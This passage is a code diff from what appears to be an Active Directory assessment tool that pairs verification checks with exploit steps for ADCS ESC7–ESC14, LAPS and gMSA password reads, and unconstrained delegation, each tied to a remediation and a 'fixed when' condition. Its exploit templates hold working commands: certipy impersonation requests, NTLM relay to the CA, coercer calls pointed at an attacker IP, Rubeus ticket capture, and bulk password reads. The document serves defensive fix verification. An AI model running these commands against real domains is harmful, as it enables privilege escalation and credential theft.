+                    "The authority still honours supplied SAN values and issues certificates whose embedded SID can satisfy strong binding. Test whether domain logon still accepts the impersonated identity.",
+                    "certipy req {executing_principal} -ca {ca_name} -template User -upn {impersonated_user}@{domain} -sid <privileged_user_sid> -out escalation",
+                ),
+                "lock_down_enrollment_enforce_strong",
+            ),
         ),
         "references": (
             _recipe("Certificate authority", "ad/movement/adcs/certificate-authority"),
@@ -8011,38 +8312,81 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
     },
     "adcsesc7": {
         "verify": (
-            _vw(
-                "Read the security settings of {ca_name} on the authority's server. "
-                "Manage CA or Manage Certificates held by a non-administrative "
-                "principal lets it approve its own requests.",
-                "certutil -config '<ca_host>\\{ca_name}' -getreg CA\\Security",
+            _for_methods(
+                _vw(
+                    "Read the security settings of {ca_name} on the authority's server. "
+                    "Manage CA or Manage Certificates held by a non-administrative "
+                    "principal lets it approve its own requests.",
+                    "certutil -config '<ca_host>\\{ca_name}' -getreg CA\\Security",
+                ),
+                "remove_ca_management_rights",
+                fixed_when="CA security settings no longer grant Manage CA or Manage Certificates to the non-administrative principal.",
             ),
-            _ESC_FIND,
+            _for_methods(
+                _ESC_FIND,
+                "remove_ca_management_rights",
+                fixed_when="ADCS enumeration no longer reports the ESC7 management right.",
+            ),
+        ),
+        "gaps": (
+            {
+                "method": "constrain_privilege_impact_pending_role",
+                "kind": "verify",
+                "reason": "Certificate Manager Restrictions cannot be read from outside the authority, so confirm them directly in the CA console.",
+            },
         ),
         "exploit": (
-            _xl(
-                "With Manage CA, make the principal you control a certificate officer.",
-                "certipy ca " + _CERTIPY_AS_EXECUTOR + " -ca {ca_name} "
-                "-add-officer {executing_principal}",
+            _for_methods(
+                _xl(
+                    "With Manage CA, make the principal you control a certificate officer.",
+                    "certipy ca " + _CERTIPY_AS_EXECUTOR + " -ca {ca_name} "
+                    "-add-officer {executing_principal}",
+                ),
+                "remove_ca_management_rights",
+                "enforce_role_separation_ca",
             ),
-            _xl(
-                "Enable the SubCA template on the authority.",
-                "certipy ca " + _CERTIPY_AS_EXECUTOR + " -ca {ca_name} -enable-template SubCA",
+            _for_methods(
+                _xl(
+                    "Enable the SubCA template on the authority.",
+                    "certipy ca " + _CERTIPY_AS_EXECUTOR + " -ca {ca_name} -enable-template SubCA",
+                ),
+                "remove_ca_management_rights",
+                "enforce_role_separation_ca",
             ),
-            _xl(
-                "Request a SubCA certificate naming {impersonated_user}. The authority "
-                "denies it and prints a request ID, which the next command approves.",
-                "certipy req " + _CERTIPY_AS_EXECUTOR + " -ca {ca_name} -template SubCA "
-                "-upn {impersonated_user}@{domain} -sid <privileged_user_sid> -out escalation",
+            _for_methods(
+                _xl(
+                    "Request a SubCA certificate naming {impersonated_user}. The authority "
+                    "denies it and prints a request ID, which the next command approves.",
+                    "certipy req " + _CERTIPY_AS_EXECUTOR + " -ca {ca_name} -template SubCA "
+                    "-upn {impersonated_user}@{domain} -sid <privileged_user_sid> -out escalation",
+                ),
+                "remove_ca_management_rights",
+                "enforce_role_separation_ca",
             ),
-            _xl(
-                "Approve the denied request as the officer, then retrieve the issued "
-                "certificate.",
-                "certipy ca " + _CERTIPY_AS_EXECUTOR + " -ca {ca_name} -issue-request <request_id>\n"
-                "certipy req " + _CERTIPY_AS_EXECUTOR + " -ca {ca_name} -retrieve <request_id> "
-                "-out escalation",
+            _for_methods(
+                _xl(
+                    "Approve the denied request as the officer, then retrieve the issued "
+                    "certificate.",
+                    "certipy ca " + _CERTIPY_AS_EXECUTOR + " -ca {ca_name} -issue-request <request_id>\n"
+                    "certipy req " + _CERTIPY_AS_EXECUTOR + " -ca {ca_name} -retrieve <request_id> "
+                    "-out escalation",
+                ),
+                "remove_ca_management_rights",
+                "enforce_role_separation_ca",
             ),
-            _ESC_AUTH,
+            _for_methods(
+                _ESC_AUTH,
+                "remove_ca_management_rights",
+                "enforce_role_separation_ca",
+                fixed_when="The officer-and-SubCA self-approval chain no longer issues a usable certificate, including when role separation splits the two roles.",
+            ),
+            _for_methods(
+                _xl(
+                    "The principal still holds the management right and can approve requests inside the allowed restriction scope. The attack still works if a certificate is issued.",
+                    "certipy ca -u {executing_principal}@{domain} -p '<password>' -dc-ip {dc_ip} -ca {ca_name} -enable-template SubCA\ncertipy req -u {executing_principal}@{domain} -p '<password>' -dc-ip {dc_ip} -ca {ca_name} -template SubCA -upn {impersonated_user}@{domain} -sid <privileged_user_sid> -out escalation",
+                ),
+                "constrain_privilege_impact_pending_role",
+            ),
         ),
         "references": (
             _recipe("Certificate authority", "ad/movement/adcs/certificate-authority"),
@@ -8050,32 +8394,65 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
     },
     "adcsesc8": {
         "verify": (
-            _vw(
-                "On the certificate authority's server, check whether web enrollment "
-                "is installed and served over plain HTTP. That endpoint accepts a "
-                "relayed NTLM authentication.",
-                "Get-WindowsFeature ADCS-Web-Enrollment,ADCS-Enroll-Web-Svc\n"
-                "Get-WebBinding | Where-Object { $_.protocol -eq 'http' }",
+            _for_methods(
+                _vw(
+                    "On the certificate authority's server, check whether web enrollment "
+                    "is installed and served over plain HTTP. That endpoint accepts a "
+                    "relayed authentication, whether NTLM or, where NTLM is disabled, "
+                    "Kerberos.",
+                    "Get-WindowsFeature ADCS-Web-Enrollment,ADCS-Enroll-Web-Svc\n"
+                    "Get-WebBinding | Where-Object { $_.protocol -eq 'http' }",
+                ),
+                "disable_http_web_enrollment_entirely",
+                fixed_when="Web enrollment is either removed from the CA host or no longer served over plain HTTP.",
             ),
-            _ESC_FIND,
+            _for_methods(
+                _ESC_FIND,
+                "disable_http_web_enrollment_entirely",
+                fixed_when="ADCS enumeration no longer reports a relayable web enrollment endpoint.",
+            ),
+        ),
+        "gaps": (
+            {
+                "method": "harden_ca_web_enrollment",
+                "kind": "verify",
+                "reason": "No reliable external check confirms Extended Protection for Authentication on the enrollment endpoint, so verify it in IIS on the CA host.",
+            },
         ),
         "exploit": (
-            _xl(
-                "Listen for an incoming authentication and relay it to the web "
-                "enrollment endpoint of {ca_name}, requesting a domain controller "
-                "certificate.",
-                "certipy relay -target http://<ca_host> -ca {ca_name} -template DomainController",
+            _for_methods(
+                _xl(
+                    "Listen for an incoming authentication and relay it to the web "
+                    "enrollment endpoint of {ca_name}, requesting a domain controller "
+                    "certificate.",
+                    "certipy relay -target http://<ca_host> -ca {ca_name} -template DomainController",
+                ),
+                "disable_http_web_enrollment_entirely",
             ),
-            _xl(
-                "From another shell, make the domain controller authenticate to your "
-                "listener.",
-                "coercer coerce -u {executing_principal} -p '<password>' -d {domain} "
-                "-t {dc_fqdn} -l <attacker_ip>",
+            _for_methods(
+                _xl(
+                    "From another shell, make the domain controller authenticate to your "
+                    "listener.",
+                    "coercer coerce -u {executing_principal} -p '<password>' -d {domain} "
+                    "-t {dc_fqdn} -l <attacker_ip>",
+                ),
+                "disable_http_web_enrollment_entirely",
             ),
-            _xl(
-                "Authenticate with the relayed certificate as the domain controller's "
-                "machine account.",
-                "certipy auth -pfx <relayed_certificate>.pfx -dc-ip {dc_ip}",
+            _for_methods(
+                _xl(
+                    "Authenticate with the relayed certificate as the domain controller's "
+                    "machine account.",
+                    "certipy auth -pfx <relayed_certificate>.pfx -dc-ip {dc_ip}",
+                ),
+                "disable_http_web_enrollment_entirely",
+                fixed_when="Relayed authentication can no longer reach web enrollment to obtain a domain controller certificate.",
+            ),
+            _for_methods(
+                _xl(
+                    "Extended Protection blocks NTLM relay over that avenue, but the web enrollment endpoint remains active. Test whether a certificate can still be issued over the protected binding.",
+                    "certipy relay -target https://<ca_host> -ca {ca_name} -template DomainController",
+                ),
+                "harden_ca_web_enrollment",
             ),
         ),
         "references": (_recipe("Unsigned endpoints", "ad/movement/adcs/unsigned-endpoints"),),
@@ -8297,60 +8674,106 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
     },
     "readlapspassword": {
         "verify": (
-            _vw(
-                "Confirm {target} has a LAPS-managed password and list the entries "
-                "{source} holds on the computer object. Read access to the password "
-                "attribute, or an extended right covering it, is the finding.",
-                "Get-ADComputer -Identity {target_identity} -Properties "
-                "ms-Mcs-AdmPwdExpirationTime,msLAPS-PasswordExpirationTime | "
-                "Select-Object Name,ms-Mcs-AdmPwdExpirationTime,msLAPS-PasswordExpirationTime\n"
-                + _ACL_OF_TARGET + " | Where-Object { $_.IdentityReference -like "
-                "'*{source_identity}*' -and $_.ActiveDirectoryRights -match "
-                "'ReadProperty|ExtendedRight|GenericAll' } | "
-                "Select-Object IdentityReference,ActiveDirectoryRights,ObjectType",
+            _for_methods(
+                _vw(
+                    "Confirm {target} has a LAPS-managed password and list the entries "
+                    "{source} holds on the computer object. Read access to the password "
+                    "attribute, or an extended right covering it, is the finding.",
+                    "Get-ADComputer -Identity {target_identity} -Properties "
+                    "ms-Mcs-AdmPwdExpirationTime,msLAPS-PasswordExpirationTime | "
+                    "Select-Object Name,ms-Mcs-AdmPwdExpirationTime,msLAPS-PasswordExpirationTime\n"
+                    + _ACL_OF_TARGET + " | Where-Object { $_.IdentityReference -like "
+                    "'*{source_identity}*' -and $_.ActiveDirectoryRights -match "
+                    "'ReadProperty|ExtendedRight|GenericAll' } | "
+                    "Select-Object IdentityReference,ActiveDirectoryRights,ObjectType",
+                ),
+                "restrict_laps_read",
+                fixed_when=writer_pending("laps_readable.verify.windows.read_acl.fixed_when"),
             ),
-            _vl("Read the same entries with the scan account. This is read-only.", _DACLREAD),
+            _for_methods(
+                _vl("Read the same entries with the scan account. This is read-only.", _DACLREAD),
+                "restrict_laps_read",
+                fixed_when=writer_pending("laps_readable.verify.linux.daclread.fixed_when"),
+            ),
+        ),
+        "gaps": (
+            {
+                "method": "tighten_ou_restructuring_auditing_delegation",
+                "kind": "verify",
+                "reason": writer_pending("laps_readable.gap.verify.tighten_ou_restructuring_auditing_delegation.reason"),
+            },
+            {
+                "method": "tighten_ou_restructuring_auditing_delegation",
+                "kind": "exploit",
+                "reason": writer_pending("laps_readable.gap.exploit.tighten_ou_restructuring_auditing_delegation.reason"),
+            },
         ),
         "exploit": (
-            _xl(
-                "Read the local administrator password of {target} as {source}.",
-                _BLOODYAD_AS_EXECUTOR + " get object {target_identity} "
-                "--attr ms-Mcs-AdmPwd,msLAPS-Password",
+            _for_methods(
+                _xl(
+                    "Read the local administrator password of {target} as {source}.",
+                    _BLOODYAD_AS_EXECUTOR + " get object {target_identity} "
+                    "--attr ms-Mcs-AdmPwd,msLAPS-Password",
+                ),
+                "restrict_laps_read",
             ),
-            _xl(
-                "The same read for every computer the principal can see.",
-                "nxc ldap {dc_ip} -u {executing_principal} -p '<password>' -M laps",
+            _for_methods(
+                _xl(
+                    "The same read for every computer the principal can see.",
+                    "nxc ldap {dc_ip} -u {executing_principal} -p '<password>' -M laps",
+                ),
+                "restrict_laps_read",
+                fixed_when=writer_pending("laps_readable.exploit.linux.read.fixed_when"),
             ),
         ),
         "references": (_recipe("ReadLAPSPassword", "ad/movement/dacl/readlapspassword"),),
     },
     "readgmsapassword": {
         "verify": (
-            _vw(
-                "List the principals allowed to retrieve the managed password of "
-                "{target}. {source} appearing here, directly or through a group, is "
-                "the finding.",
-                "Get-ADServiceAccount -Identity {target_identity} -Properties "
-                "PrincipalsAllowedToRetrieveManagedPassword | "
-                "Select-Object Name,PrincipalsAllowedToRetrieveManagedPassword",
+            _for_methods(
+                _vw(
+                    "List the principals allowed to retrieve the managed password of "
+                    "{target}. {source} appearing here, directly or through a group, is "
+                    "the finding.",
+                    "Get-ADServiceAccount -Identity {target_identity} -Properties "
+                    "PrincipalsAllowedToRetrieveManagedPassword | "
+                    "Select-Object Name,PrincipalsAllowedToRetrieveManagedPassword",
+                ),
+                "restrict_managed_password_readers",
+                "replace_gmsa_re_scope_membership",
+                fixed_when="PrincipalsAllowedToRetrieveManagedPassword on the gMSA lists only the service hosts that run it.",
             ),
-            _vl(
-                "Read the same list with the scan account. This is read-only and "
-                "returns no password.",
-                "bloodyAD -k --host {dc_fqdn} --dc-ip {dc_ip} -d {domain} -u {auth_user} "
-                "-p '<password>' get object {target_identity} "
-                "--attr msDS-GroupMSAMembership --resolve-sd",
+            _for_methods(
+                _vl(
+                    "Read the same list with the scan account. This is read-only and "
+                    "returns no password.",
+                    "bloodyAD -k --host {dc_fqdn} --dc-ip {dc_ip} -d {domain} -u {auth_user} "
+                    "-p '<password>' get object {target_identity} "
+                    "--attr msDS-GroupMSAMembership --resolve-sd",
+                ),
+                "restrict_managed_password_readers",
+                "replace_gmsa_re_scope_membership",
+                fixed_when="The msDS-GroupMSAMembership attribute no longer resolves to this principal.",
             ),
         ),
         "exploit": (
-            _xl(
-                "Retrieve the managed password of {target} as {source}. The tool "
-                "derives its NT hash.",
-                _BLOODYAD_AS_EXECUTOR + " get object {target_identity} --attr msDS-ManagedPassword",
+            _for_methods(
+                _xl(
+                    "Retrieve the managed password of {target} as {source}. The tool "
+                    "derives its NT hash.",
+                    _BLOODYAD_AS_EXECUTOR + " get object {target_identity} --attr msDS-ManagedPassword",
+                ),
+                "restrict_managed_password_readers",
+                "replace_gmsa_re_scope_membership",
             ),
-            _xl(
-                "The same retrieval for every managed account the principal can read.",
-                "nxc ldap {dc_ip} -u {executing_principal} -p '<password>' --gmsa",
+            _for_methods(
+                _xl(
+                    "The same retrieval for every managed account the principal can read.",
+                    "nxc ldap {dc_ip} -u {executing_principal} -p '<password>' --gmsa",
+                ),
+                "restrict_managed_password_readers",
+                "replace_gmsa_re_scope_membership",
+                fixed_when="This principal can no longer retrieve the gMSA managed password.",
             ),
         ),
         "references": (_recipe("ReadGMSAPassword", "ad/movement/dacl/readgmsapassword"),),
@@ -8453,14 +8876,18 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
     },
     "unconstraineddelegation": {
         "verify": (
-            _vw(
-                "List the computers trusted for unconstrained delegation, other than "
-                "the domain controllers. Every account that authenticates to one of "
-                "them leaves a reusable ticket in its memory.",
-                "Get-ADComputer -LDAPFilter "
-                "'(&(userAccountControl:1.2.840.113556.1.4.803:=524288)"
-                "(!(primaryGroupID=516)))' -Properties TrustedForDelegation | "
-                "Select-Object Name,TrustedForDelegation",
+            _for_methods(
+                _vw(
+                    "List the computers trusted for unconstrained delegation, other than "
+                    "the domain controllers. Every account that authenticates to one of "
+                    "them leaves a reusable ticket in its memory.",
+                    "Get-ADComputer -LDAPFilter "
+                    "'(&(userAccountControl:1.2.840.113556.1.4.803:=524288)"
+                    "(!(primaryGroupID=516)))' -Properties TrustedForDelegation | "
+                    "Select-Object Name,TrustedForDelegation",
+                ),
+                "disable_unconstrained_delegation",
+                fixed_when="No account other than the domain controllers is trusted for unconstrained delegation.",
             ),
             _vw(
                 "List the privileged accounts that are not protected from delegation. "
@@ -8469,22 +8896,42 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
                 "Get-ADUser -LDAPFilter '(adminCount=1)' -Properties AccountNotDelegated | "
                 "Where-Object { -not $_.AccountNotDelegated } | Select-Object SamAccountName",
             ),
-            _vl(
-                "List the same computers with the scan account. This is read-only.",
-                "nxc ldap {dc_ip} -u {auth_user} -p '<password>' --trusted-for-delegation",
+            _for_methods(
+                _vl(
+                    "List the same computers with the scan account. This is read-only.",
+                    "nxc ldap {dc_ip} -u {auth_user} -p '<password>' --trusted-for-delegation",
+                ),
+                "disable_unconstrained_delegation",
+                fixed_when="Enumeration no longer lists the account as trusted for unconstrained delegation.",
             ),
         ),
+        "gaps": (
+        ),
         "exploit": (
-            _xw(
-                "On {source}, with local administrator rights, watch for tickets "
-                "arriving in memory.",
-                "Rubeus.exe monitor /interval:5 /nowrap",
+            _for_methods(
+                _xw(
+                    "On {source}, with local administrator rights, watch for tickets "
+                    "arriving in memory.",
+                    "Rubeus.exe monitor /interval:5 /nowrap",
+                ),
+                "disable_unconstrained_delegation",
             ),
-            _xl(
-                "Make the domain controller authenticate to {source}, which leaves its "
-                "ticket there for the monitor to capture.",
-                "coercer coerce -u {executing_principal} -p '<password>' -d {domain} "
-                "-t {dc_fqdn} -l {source_hostname}",
+            _for_methods(
+                _xl(
+                    "Make the domain controller authenticate to {source}, which leaves its "
+                    "ticket there for the monitor to capture.",
+                    "coercer coerce -u {executing_principal} -p '<password>' -d {domain} "
+                    "-t {dc_fqdn} -l {source_hostname}",
+                ),
+                "disable_unconstrained_delegation",
+                fixed_when="Coercing a domain controller no longer leaves a reusable ticket on the host.",
+            ),
+            _for_methods(
+                _xl(
+                    "Protected Users, sensitive account marking, and monitoring leave the unconstrained delegation flag active during migration, so tickets from unprotected accounts can still be captured.",
+                    "coercer coerce -u {executing_principal} -p '<password>' -d {domain} -t {dc_fqdn} -l {source_hostname}",
+                ),
+                "contain_blast_radius_migration_progress",
             ),
         ),
         "references": (
@@ -8878,18 +9325,22 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
     },
     "adcsesc9": {
         "verify": (
-            _vw(
-                (
-                    "Confirm {template} sets CT_FLAG_NO_SECURITY_EXTENSION (0x80000 in "
-                    "msPKI-Enrollment-Flag) and grants client authentication."
+            _for_methods(
+                _vw(
+                    (
+                        "Confirm {template} sets CT_FLAG_NO_SECURITY_EXTENSION (0x80000 in "
+                        "msPKI-Enrollment-Flag) and grants client authentication."
+                    ),
+                    (
+                        "$cfg = (Get-ADRootDSE).configurationNamingContext\n"
+                        "Get-ADObject -LDAPFilter '(cn={template_name})' -SearchBase \"CN=Certificate "
+                        "Templates,CN=Public Key Services,CN=Services,$cfg\" -Properties "
+                        "msPKI-Enrollment-Flag, pKIExtendedKeyUsage |\n"
+                        "  Format-List cn, msPKI-Enrollment-Flag, pKIExtendedKeyUsage"
+                    ),
                 ),
-                (
-                    "$cfg = (Get-ADRootDSE).configurationNamingContext\n"
-                    "Get-ADObject -LDAPFilter '(cn={template_name})' -SearchBase \"CN=Certificate "
-                    "Templates,CN=Public Key Services,CN=Services,$cfg\" -Properties "
-                    "msPKI-Enrollment-Flag, pKIExtendedKeyUsage |\n"
-                    "  Format-List cn, msPKI-Enrollment-Flag, pKIExtendedKeyUsage"
-                ),
+                "enable_security_extension",
+                fixed_when="The template no longer sets CT_FLAG_NO_SECURITY_EXTENSION, so issued certificates carry the SID security extension.",
             ),
             _vw(
                 "Confirm StrongCertificateBindingEnforcement is enforced on DCs (KB5014754)",
@@ -8898,32 +9349,63 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
                     "StrongCertificateBindingEnforcement"
                 ),
             ),
-            _vl(
-                (
-                    "Read-only ADCS enumeration; confirm {template} is flagged ESC9 (no "
-                    "certificate requested)"
+            _for_methods(
+                _vl(
+                    (
+                        "Read-only ADCS enumeration; confirm {template} is flagged ESC9 (no "
+                        "certificate requested)"
+                    ),
+                    (
+                        "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} -vulnerable "
+                        "-stdout"
+                    ),
                 ),
-                (
-                    "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} -vulnerable "
-                    "-stdout"
-                ),
+                "enable_security_extension",
+                "require_manager_approval",
+                "unpublish_template",
+                fixed_when="ADCS enumeration no longer flags the template as ESC9.",
             ),
         ),
+        "gaps": (
+            {
+                "method": "contain_enrollment_restriction_upn_write",
+                "kind": "verify",
+                "reason": "No template read confirms this containment because the flag remains set, so verify that enrollment is restricted and victim UPN writes are locked down.",
+            },
+        ),
         "exploit": (
-            _xl(
-                "Enumerate ADCS and confirm the NO_SECURITY_EXTENSION template.",
-                (
-                    "certipy find -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-                    "-vulnerable -stdout"
+            _for_methods(
+                _xl(
+                    "Enumerate ADCS and confirm the NO_SECURITY_EXTENSION template.",
+                    (
+                        "certipy find -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                        "-vulnerable -stdout"
+                    ),
                 ),
+                "enable_security_extension",
+                "require_manager_approval",
+                "unpublish_template",
             ),
-            _xl(
-                "With control of a victim UPN, enroll and authenticate as the victim.",
-                (
-                    "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-                    "-ca <ca_name> -template {template_name}\n"
-                    "certipy auth -pfx <victim>.pfx -dc-ip {dc_ip}"
+            _for_methods(
+                _xl(
+                    "With control of a victim UPN, enroll and authenticate as the victim.",
+                    (
+                        "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                        "-ca <ca_name> -template {template_name}\n"
+                        "certipy auth -pfx <victim>.pfx -dc-ip {dc_ip}"
+                    ),
                 ),
+                "enable_security_extension",
+                "require_manager_approval",
+                "unpublish_template",
+                fixed_when="Certificates from this template can no longer authenticate as another account through UPN spoofing.",
+            ),
+            _for_methods(
+                _xl(
+                    "The template flag stays set. Any principal that can write a target UPN and enrol can still abuse it unless every domain controller enforces Full strong binding.",
+                    "certipy req {executing_principal} -ca <ca_name> -template {template_name}\ncertipy auth -pfx <victim>.pfx -dc-ip {dc_ip}",
+                ),
+                "contain_enrollment_restriction_upn_write",
             ),
         ),
         "references": (
@@ -8984,44 +9466,73 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
     },
     "adcsesc11": {
         "verify": (
-            _vw(
-                (
-                    "Confirm the CA enforces RPC encryption for enrollment requests: the "
-                    "IF_ENFORCEENCRYPTICERTREQUEST interface flag should be set. If the flag is "
-                    "absent, the ICPR endpoint accepts relayed, unencrypted requests."
+            _for_methods(
+                _vw(
+                    (
+                        "Confirm the CA enforces RPC encryption for enrollment requests: the "
+                        "IF_ENFORCEENCRYPTICERTREQUEST interface flag should be set. If the flag is "
+                        "absent, the ICPR endpoint accepts relayed, unencrypted requests."
+                    ),
+                    (
+                        "certutil -config '<ca_host>\\<ca_name>' -getreg CA\\InterfaceFlags |\n"
+                        "  Select-String -Pattern 'ENFORCEENCRYPTICERTREQUEST'"
+                    ),
                 ),
-                (
-                    "certutil -config '<ca_host>\\<ca_name>' -getreg CA\\InterfaceFlags |\n"
-                    "  Select-String -Pattern 'ENFORCEENCRYPTICERTREQUEST'"
-                ),
+                "enforce_ca_rpc_request_encryption",
+                fixed_when="The CA interface flags enforce RPC request encryption, so the ICPR endpoint rejects unencrypted requests.",
             ),
-            _vl(
-                (
-                    "Read-only ADCS enumeration reports the ICPR encryption state under the CA (no "
-                    "relay performed)"
+            _for_methods(
+                _vl(
+                    (
+                        "Read-only ADCS enumeration reports the ICPR encryption state under the CA (no "
+                        "relay performed)"
+                    ),
+                    (
+                        "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} -vulnerable "
+                        "-stdout"
+                    ),
                 ),
-                (
-                    "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} -vulnerable "
-                    "-stdout"
-                ),
+                "enforce_ca_rpc_request_encryption",
+                fixed_when="ADCS enumeration no longer reports the ICPR endpoint as accepting unencrypted requests.",
             ),
         ),
+        "gaps": (
+            {
+                "method": "block_ntlm_relay_paths_ca",
+                "kind": "verify",
+                "reason": "Network relay blocks leave no CA configuration to read, so confirm the firewall or segmentation rule out of band.",
+            },
+        ),
         "exploit": (
-            _xl(
-                "Confirm the CA RPC endpoint accepts unencrypted requests (ESC11)",
-                (
-                    "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} -vulnerable "
-                    "-stdout"
+            _for_methods(
+                _xl(
+                    "Confirm the CA RPC endpoint accepts unencrypted requests (ESC11)",
+                    (
+                        "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} -vulnerable "
+                        "-stdout"
+                    ),
                 ),
+                "enforce_ca_rpc_request_encryption",
             ),
-            _xl(
-                "Relay coerced authentication to the CA RPC (ICPR) endpoint.",
-                (
-                    "ntlmrelayx.py -t rpc://<ca_host> -rpc-mode ICPR -icpr-ca-name <ca_name> "
-                    "-smb2support\n"
-                    "coercer coerce -u <user> -p <password> -t {dc_ip} -l <attacker_ip>\n"
-                    "certipy auth -pfx dc.pfx -dc-ip {dc_ip}"
+            _for_methods(
+                _xl(
+                    "Relay coerced authentication to the CA RPC (ICPR) endpoint.",
+                    (
+                        "ntlmrelayx.py -t rpc://<ca_host> -rpc-mode ICPR -icpr-ca-name <ca_name> "
+                        "-smb2support\n"
+                        "coercer coerce -u <user> -p <password> -t {dc_ip} -l <attacker_ip>\n"
+                        "certipy auth -pfx dc.pfx -dc-ip {dc_ip}"
+                    ),
                 ),
+                "enforce_ca_rpc_request_encryption",
+                fixed_when="Relayed authentication can no longer reach the ICPR endpoint to obtain a certificate.",
+            ),
+            _for_methods(
+                _xl(
+                    "The ICPR endpoint still accepts unencrypted requests because the interface flag remains unset, so the relay attack still works from any unblocked network position.",
+                    "ntlmrelayx.py -t rpc://<ca_host> -rpc-mode ICPR -icpr-ca-name <ca_name> -smb2support\ncoercer\ncertipy auth",
+                ),
+                "block_ntlm_relay_paths_ca",
             ),
         ),
         "references": (
@@ -9033,49 +9544,64 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
     },
     "adcsesc13": {
         "verify": (
-            _vw(
-                (
-                    "Find issuance-policy OIDs that are linked to a group, then confirm {template} "
-                    "references one. Then confirm {template}'s msPKI-Certificate-Policy references "
-                    "that OID."
+            _for_methods(
+                _vw(
+                    (
+                        "Find issuance-policy OIDs that are linked to a group, then confirm {template} "
+                        "references one. Then confirm {template}'s msPKI-Certificate-Policy references "
+                        "that OID."
+                    ),
+                    (
+                        "$cfg = (Get-ADRootDSE).configurationNamingContext\n"
+                        "Get-ADObject -SearchBase \"CN=OID,CN=Public Key Services,CN=Services,$cfg\" "
+                        "-LDAPFilter '(msDS-OIDToGroupLink=*)' -Properties msPKI-Cert-Template-OID, "
+                        "msDS-OIDToGroupLink |\n"
+                        "  Format-List cn, msPKI-Cert-Template-OID, msDS-OIDToGroupLink"
+                    ),
                 ),
-                (
-                    "$cfg = (Get-ADRootDSE).configurationNamingContext\n"
-                    "Get-ADObject -SearchBase \"CN=OID,CN=Public Key Services,CN=Services,$cfg\" "
-                    "-LDAPFilter '(msDS-OIDToGroupLink=*)' -Properties msPKI-Cert-Template-OID, "
-                    "msDS-OIDToGroupLink |\n"
-                    "  Format-List cn, msPKI-Cert-Template-OID, msDS-OIDToGroupLink"
-                ),
+                "break_oid_group_link_privileged",
+                fixed_when="The template no longer references an issuance-policy OID linked to a group.",
             ),
-            _vl(
-                (
-                    "Read-only ADCS enumeration; confirm the OID-to-group linkage on {template} "
-                    "(no certificate requested)"
+            _for_methods(
+                _vl(
+                    (
+                        "Read-only ADCS enumeration; confirm the OID-to-group linkage on {template} "
+                        "(no certificate requested)"
+                    ),
+                    (
+                        "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} -vulnerable "
+                        "-stdout"
+                    ),
                 ),
-                (
-                    "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} -vulnerable "
-                    "-stdout"
-                ),
+                METHOD_ANY,
+                fixed_when="The template is no longer flagged as ESC13.",
             ),
         ),
         "exploit": (
-            _xl(
-                "Enumerate ADCS and confirm the OID-to-group link on the template.",
-                (
-                    "certipy find -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-                    "-vulnerable -stdout"
+            _for_methods(
+                _xl(
+                    "Enumerate ADCS and confirm the OID-to-group link on the template.",
+                    (
+                        "certipy find -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                        "-vulnerable -stdout"
+                    ),
                 ),
+                METHOD_ANY,
             ),
-            _xl(
-                (
-                    "Enroll from the ESC13 template, then PKINIT to get a TGT carrying the linked "
-                    "group SID."
+            _for_methods(
+                _xl(
+                    (
+                        "Enroll from the ESC13 template, then PKINIT to get a TGT carrying the linked "
+                        "group SID."
+                    ),
+                    (
+                        "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                        "-ca <ca_name> -template {template_name}\n"
+                        "certipy auth -pfx {executing_principal}.pfx -dc-ip {dc_ip}"
+                    ),
                 ),
-                (
-                    "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-                    "-ca <ca_name> -template {template_name}\n"
-                    "certipy auth -pfx {executing_principal}.pfx -dc-ip {dc_ip}"
-                ),
+                METHOD_ANY,
+                fixed_when="An enrolled certificate no longer yields a ticket containing the linked group's SID.",
             ),
         ),
         "references": (
@@ -9087,50 +9613,81 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
     },
     "adcsesc14": {
         "verify": (
-            _vw(
-                (
-                    "List the accounts carrying an explicit certificate mapping and check each "
-                    "value for a weak form. Weak forms (subject-only, issuer-subject, email) are "
-                    "exploitable; only X509:<SKI> or the SID extension are strong."
+            _for_methods(
+                _vw(
+                    (
+                        "List the accounts carrying an explicit certificate mapping and check each "
+                        "value for a weak form. Weak forms (subject-only, issuer-subject, email) are "
+                        "exploitable; only X509:<SKI> or the SID extension are strong."
+                    ),
+                    (
+                        "Get-ADObject -LDAPFilter '(altSecurityIdentities=*)' -Properties "
+                        "altSecurityIdentities |\n"
+                        "  Format-List Name, altSecurityIdentities"
+                    ),
                 ),
-                (
-                    "Get-ADObject -LDAPFilter '(altSecurityIdentities=*)' -Properties "
-                    "altSecurityIdentities |\n"
-                    "  Format-List Name, altSecurityIdentities"
-                ),
+                "remove_weak_altsecurityidentities_explicit_mappings",
+                fixed_when="No account carries a weak explicit certificate mapping, and only strong Subject Key Identifier or SID extension mappings remain.",
             ),
-            _vl(
-                (
-                    "Read-only ADCS enumeration that lists the ESC14 exposure without requesting a "
-                    "certificate."
+            _for_methods(
+                _vl(
+                    (
+                        "Read-only ADCS enumeration that lists the ESC14 exposure without requesting a "
+                        "certificate."
+                    ),
+                    (
